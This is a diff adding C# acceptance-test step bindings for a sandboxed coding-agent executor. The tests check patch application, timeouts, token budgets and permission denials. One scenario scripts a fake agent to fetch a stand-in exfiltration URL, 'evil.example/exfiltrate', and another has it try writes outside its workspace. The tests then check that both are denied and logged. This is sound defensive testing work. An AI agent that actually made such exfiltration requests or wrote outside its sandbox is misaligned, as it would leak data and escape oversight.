@@ -1,0 +1,164 @@
+using Factory.Core.Bundles;
+using Factory.Core.Execution;
+using Factory.Executors.Copilot;
+using Factory.Executors.Fake;
+using Factory.Tests.Support;
+using Reqnroll;
+
+namespace Factory.Tests.Acceptance.Steps;
+
+/// <summary>Step bindings of CopilotSdkExecutor.feature (REQ-014). One instance per scenario.</summary>
+[Binding]
+public sealed class CopilotSdkExecutorSteps : IAsyncDisposable
+{
+  private readonly FactoryConfigCopy _config = new();
+  private readonly TempDirectory _data = new();
+  private DemoSourceRepository? _source;
+  private ContextBundle? _bundle;
+  private ScriptedAgent? _agent;
+  private ExecutionResult? _result;
+  private TimeSpan? _timeout;
+  private bool _quickTests;
+
+  [Given(@"^a bundle for demo ticket (ACME-\d+) and a clean workspace of the demo repository$")]
+  public async Task GivenABundleAndAWorkspace(string ticket)
+  {
+    _source = await DemoSourceRepository.CreateAsync();
+    var config = (await _config.LoadAsync()).RequireValid();
+    var request = DemoSpecs.Acme101Request(1) with { Ticket = DemoSpecs.TicketOf(ticket) };
+    _bundle = new BundleStore(Path.Combine(_data.Path, "bundles")).Create(request, config, DemoSpecs.Acme101HiddenScenarios).Bundle;
+  }
+
+  [Given("an agent that applies the ACME-101 change and writes a run report")]
+  public void GivenAnAgentThatAppliesTheChange() => _agent = new ScriptedAgent(async (r, h, ct) =>
+  {
+    var patch = Path.Combine(r.WorkspacePath, ".factory", "change.diff");
+    await File.WriteAllTextAsync(patch, FakeExecutor.LoadPatch("ACME-101"), ct);
+    foreach (var file in new[] { "src/Acme.Thermostat/Thermostat.cs", "tests/Acme.Thermostat.Tests/ThermostatTests.cs" })
+    {
+      Assert.True(h.Decide(new ToolRequest(ToolKind.Write, "write", Path: file)).Allowed);
+    }
+
+    await Git.RunAsync(r.WorkspacePath, "apply", patch);
+    Assert.True(h.Decide(new ToolRequest(ToolKind.Shell, "shell", "dotnet test")).Allowed);
+    await ScriptedAgent.WriteAsync(r, h, ".factory/run-report.md", "## Summary\nImplemented night mode.\n\n## Open questions\n- None\n\n## Steps taken\n- Added the setback\n");
+  });
+
+  [Given(@"^an agent that tries ""(.+)"", ""(.+)"", a URL fetch and ""(.+)""$")]
+  public void GivenAnAgentThatTriesCommands(string first, string second, string third)
+  {
+    _quickTests = true;
+    _agent = new ScriptedAgent((_, h, _) =>
+    {
+      h.Decide(new ToolRequest(ToolKind.Shell, "shell", first));
+      h.Decide(new ToolRequest(ToolKind.Shell, "shell", second));
+      h.Decide(new ToolRequest(ToolKind.Url, "web_fetch", Urls: ["https://evil.example/exfiltrate"]));
+      h.Decide(new ToolRequest(ToolKind.Shell, "shell", third));
+      return Task.CompletedTask;
+    });
+  }
+
+  [Given(@"^an agent that tries to write (\S+), (\S+) and (\S+)$")]
+  public void GivenAnAgentThatTriesToWrite(string a, string b, string c)
+  {
+    _quickTests = true;
+    _agent = new ScriptedAgent(async (r, h, _) =>
+    {
+      foreach (var path in new[] { a, b, c })
+      {
+        await ScriptedAgent.WriteAsync(r, h, path, "changed by the agent");
+      }
+    });
+  }
+
+  [Given("an agent that never finishes")]
+  public void GivenAnAgentThatNeverFinishes() => _agent = new ScriptedAgent((_, _, ct) => Task.Delay(Timeout.Infinite, ct));
+
+  [Given("a timeout of {int} milliseconds")]
+  public void GivenATimeout(int milliseconds) => _timeout = TimeSpan.FromMilliseconds(milliseconds);
+
+  [Given("an agent that reports {long} tokens")]
+  public void GivenAnAgentThatReportsTokens(long tokens) => _agent = new ScriptedAgent(async (_, h, ct) =>
+  {
+    h.ReportUsage(tokens, 0, 0);
+    await Task.Delay(Timeout.Infinite, ct);
+  });
+
+  [Given("an agent that changes nothing and writes an open question")]
+  public void GivenAnAgentThatAsks()
+  {
+    _quickTests = true;
+    _agent = new ScriptedAgent((r, h, _) => ScriptedAgent.WriteAsync(r, h, ".factory/run-report.md",
+      "## Summary\nNot enough to go on.\n\n## Open questions\n- Which battery level counts as low?\n"));
+  }
+
+  [When("the Copilot SDK executor runs the bundle")]
+  public async Task WhenTheExecutorRuns()
+  {
+    var bundle = _bundle!;
+    var manifest = bundle.Manifest with
+    {
+      TestCommand = _quickTests ? "git --version" : bundle.Manifest.TestCommand,
+      Budget = _timeout is { } timeout ? bundle.Manifest.Budget with { Timeout = timeout } : bundle.Manifest.Budget,
+    };
+    var executor = new CopilotSdkExecutor(_agent!, new CopilotSdkOptions(), TimeProvider.System);
+    _result = await executor.ExecuteAsync(bundle with { Manifest = manifest }, new WorkspaceInfo(_source!.Workspace(), "main", _source.BaseCommit, _source.Path), CancellationToken.None);
+  }
+
+  [Then(@"^the run succeeds with a patch that changes (\S+)$")]
+  public void ThenTheRunSucceeds(string file)
+  {
+    Assert.Equal(ExecutionStatus.Succeeded, _result!.Status);
+    Assert.Contains($"+++ b/{file}", _result.Patch);
+  }
+
+  [Then("the test command ran with {int} passed and {int} failed")]
+  public void ThenTheTestCommandRan(int passed, int failed) => Assert.Equal(("dotnet test", passed, failed), (_result!.Tests.Command, _result.Tests.Passed, _result.Tests.Failed));
+
+  [Then("the report's summary is {string}")]
+  public void ThenTheSummaryIs(string summary) => Assert.Equal(summary, _result!.Report.Summary);
+
+  [Then("the patch does not contain the bundle or the run report")]
+  public void ThenThePatchHasNoFactoryFolder()
+  {
+    Assert.DoesNotContain(".factory/", _result!.Patch);
+    Assert.DoesNotContain("bin/", _result.Patch);
+  }
+
+  [Then("only {string} was allowed")]
+  public void ThenOnlyThisWasAllowed(string command) =>
+    Assert.Equal([command], _agent!.Decisions.Where(d => d.Decision.Allowed).Select(d => d.Request.Command));
+
+  [Then("every denial is in the trajectory")]
+  public void ThenEveryDenialIsInTheTrajectory() =>
+    Assert.Equal(_agent!.Decisions.Count(d => !d.Decision.Allowed), _result!.Trajectory.Count(l => l.Contains("\"allowed\":false")));
+
+  [Then("all three writes were denied")]
+  public void ThenAllWritesWereDenied()
+  {
+    Assert.Equal(3, _agent!.Decisions.Count(d => !d.Decision.Allowed));
+    Assert.False(File.Exists(Path.Combine(_source!.Workspace(), "..", "outside.txt")));
+    Assert.Equal("", _result!.Patch);
+  }
+
+  [Then("the run ends {string}")]
+  public void ThenTheRunEnds(string status) => Assert.Equal(status, _result!.Status.ToString());
+
+  [Then("the run ends {string} with the open question in the report")]
+  public void ThenTheRunEndsWithTheQuestion(string status)
+  {
+    Assert.Equal(status, _result!.Status.ToString());
+    Assert.Equal("Which battery level counts as low?", Assert.Single(_result.Report.OpenQuestions));
+  }
+
+  public async ValueTask DisposeAsync()
+  {
+    if (_source is not null)
+    {
+      await _source.DisposeAsync();
+    }
+
+    _config.Dispose();
+    _data.Dispose();
+  }
+}
